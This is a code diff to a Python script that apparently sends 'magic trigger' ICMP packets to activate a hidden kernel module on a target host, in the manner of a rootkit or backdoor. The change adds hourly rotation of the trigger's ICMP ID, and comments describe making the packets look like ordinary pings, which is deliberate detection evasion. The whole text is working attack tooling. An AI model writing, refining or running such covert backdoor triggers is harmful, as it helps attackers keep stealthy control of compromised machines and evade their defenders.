@@ -34,6 +34,12 @@ assert len(TRIGGER_SECRET) == 32, "TRIGGER_SECRET must be exactly 32 bytes"
 # Must match NCH_ICMP_ID baked into the kernel module.
 NCH_ICMP_ID = int(hashlib.sha256(TRIGGER_SECRET[:32] + b'id').hexdigest()[:4], 16)
 
+# Fix 2: hourly ICMP ID rotation — matches kernel icmp_id_matches().
+# base_id XOR current_hour so the on-wire ID changes every hour.
+_icmp_base_id = NCH_ICMP_ID
+_icmp_hour = int(time.time()) // 3600
+icmp_id = (_icmp_base_id ^ (_icmp_hour & 0xFFFF)) & 0xFFFF
+
 
 def rotl32(x, n):
     return ((x << n) | (x >> (32 - n))) & 0xffffffff
@@ -117,7 +123,8 @@ def send_magic_trigger(target_ip, count=3, interval=1.0):
         return False
 
     print("[*] Target: {}".format(target_ip))
-    print("[*] ICMP ID: 0x{:04x} (magic marker, matches module NCH_ICMP_ID)".format(NCH_ICMP_ID))
+    print("[*] ICMP ID: 0x{:04x} (hourly-rotating; base=0x{:04x}, hour={})".format(
+        icmp_id, _icmp_base_id, _icmp_hour))
     print("[*] Sending {} packets with interval of {}s".format(count, interval))
     print()
 
@@ -127,7 +134,7 @@ def send_magic_trigger(target_ip, count=3, interval=1.0):
             # F12: ICMP ID == NCH_ICMP_ID is the trigger marker.
             # seq is random(1,65534) — looks like a standard ping counter.
             seq = random.randint(1, 65534)
-            packet = create_icmp_packet(NCH_ICMP_ID, seq)
+            packet = create_icmp_packet(icmp_id, seq)
             sock.sendto(packet, (target_ip, 0))
             print("[+] Packet {}/{} sent [{} bytes]".format(i+1, count, len(packet)))
             success_count += 1
